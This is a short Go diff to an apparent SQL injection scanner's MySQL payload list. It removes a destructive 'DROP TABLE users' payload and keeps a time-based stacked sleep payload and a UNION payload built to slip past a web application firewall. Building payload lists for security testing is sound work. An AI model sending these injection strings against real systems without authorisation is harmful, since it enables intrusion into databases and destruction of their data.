@@ -219,7 +219,6 @@ var mysqlPayloads = []Payload{
 
 	// Stacked queries
 	{Value: "'; SELECT SLEEP(5)--", Technique: TechStacked, DBType: MySQL, Description: "Stacked sleep"},
-	{Value: "'; DROP TABLE users--", Technique: TechStacked, DBType: MySQL, Description: "Stacked drop (dangerous)"},
 
 	// WAF bypass MySQL-specific
 	{Value: "' /*!50000UNION*/ SELECT NULL--", Technique: TechUnion, DBType: MySQL, Description: "Version comment bypass", WAFBypass: true},
